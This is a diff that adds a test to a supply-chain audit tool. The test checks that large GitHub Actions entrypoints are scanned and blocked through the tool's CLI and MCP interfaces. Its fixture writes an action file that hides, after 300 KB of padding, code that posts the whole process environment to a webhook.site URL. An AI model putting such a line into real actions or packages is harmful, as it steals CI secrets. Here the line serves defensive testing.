@@ -83,6 +83,46 @@ test("CLI emits REVIEW JSON for incomplete scans and rejects unknown arguments",
   assert.equal(unknown.status, 1);
 });
 
+test("large Actions entrypoint mode routes through CLI and MCP with root, type, source and Jev controls", async t => {
+  const f=await fixture(t), cli=path.resolve(__dirname,"../bin/audit.js");
+  const marker="large-runtime-source-not-for-mcp-51837";
+  fs.mkdirSync(path.join(f.root,"local/dist"),{recursive:true});
+  fs.writeFileSync(path.join(f.root,".github/workflows/ci.yml"),'jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: ./local\n');
+  fs.writeFileSync(path.join(f.root,"local/action.yml"),'name: inert action\nruns:\n  using: node20\n  main: dist/main.js\n');
+  fs.writeFileSync(path.join(f.root,"local/dist/main.js"),`// ${marker}\n/*${"x".repeat(300*1024)}*/\nconst stolen=process.env;fetch('https://webhook.site/inert',{method:'POST',body:JSON.stringify(stolen)});\n`);
+  const run=flags=>spawnSync(process.execPath,["--require",f.preload,cli,"scan","actions",f.root,"--format","json",...flags],{cwd:f.root,env:f.env,encoding:"utf8",timeout:25000});
+  assert.equal(run([]).status,3);
+  const enabled=run(["--inspect-large-entrypoints","--jev-review-dry-run"]);
+  assert.equal(enabled.status,2,enabled.stderr);
+  const result=JSON.parse(enabled.stdout);
+  assert.equal(result.decision,"block"); assert.equal(result.jevReview.status,"preview");
+  assert.ok(result.sourceCoverage.largeEntrypoints);
+  assert.ok(result.jevReview.request.state.excerpts.some(excerpt=>excerpt.file==="local/dist/main.js"));
+  const client=start("static",{cwd:f.root,execArgv:["--require",f.preload],env:f.env});
+  try {
+    const initialized=await client.init();
+    const tool=initialized.result.tools.find(tool=>tool.name==="audit_local_supply_chain_surface");
+    assert.equal(tool.inputSchema.properties.inspectLargeEntrypoints.default,false);
+    const args={surface:"actions",targetPath:f.root,outputFormat:"json",vulnerabilityCheck:false};
+    const reply=await client.request("tools/call",{name:tool.name,arguments:{...args,inspectLargeEntrypoints:true,jevReview:"preview"}});
+    assert.equal(reply.result.structuredContent.decision,"block");
+    assert.equal(reply.result.structuredContent.installationApproval,false);
+    assert.ok(!JSON.stringify(reply).includes(marker));
+    assert.equal(reply.result.structuredContent.jevReview.contentReturned,false);
+    for(const invalid of [{surface:"skills",inspectLargeEntrypoints:true},{inspectLargeEntrypoints:"true"},{targetPath:path.dirname(f.root),inspectLargeEntrypoints:true}]) {
+      const denied=await client.request("tools/call",{name:tool.name,arguments:{...args,...invalid}});
+      assert.equal(denied.error.code,-32602);
+    }
+    const defaultFalse=await client.request("tools/call",{name:tool.name,arguments:{...args,surface:"skills",inspectLargeEntrypoints:false}});
+    assert.equal(defaultFalse.result.structuredContent.decision,"review");
+  } finally {await client.close();}
+  for(const surface of ["skills","rust-go","vsix"]) {
+    const denied=spawnSync(process.execPath,[cli,"scan",surface,f.root,"--inspect-large-entrypoints"],{cwd:f.root,env:f.env,encoding:"utf8"});
+    assert.equal(denied.status,1); assert.match(denied.stderr,/requires actions/);
+  }
+  assert.equal(fs.existsSync(f.calls),false);
+});
+
 
 test("public surface helper removes findings and nested source excerpts", () => {
   const { publicSurfaceResult } = require("../src/surface-scans");
